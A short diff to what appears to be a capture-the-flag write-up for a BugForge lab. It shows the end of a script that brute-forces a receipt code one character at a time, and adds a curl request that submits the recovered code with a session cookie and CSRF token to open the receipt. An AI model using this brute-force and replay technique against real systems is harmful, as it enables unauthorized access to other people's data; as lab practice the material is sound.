@@ -28,3 +28,14 @@ for i in $(seq 1 6); do
 done
 echo "[=] Code: RBX-$known"
 ```
+
+### then open it
+
+```
+curl -sS -k 'https://lab-17****16-s8zhav.labs-app.bugforge.io/api/receipts/open' \
+  -X POST \
+  -H 'Cookie: relaybox_session=84eaa6b1d****4b9ecc6abf154891a12bdc738' \
+  -H 'Content-Type: application/json' \
+  -H 'X-CSRF-Token: 6ba24ed7d5dcefa****11665774640cc4b4ac5b1a8c' \
+  --data-raw '{"shipmentRef":"RB-7731-KM","code":"RBX-c4243e"}'
+```
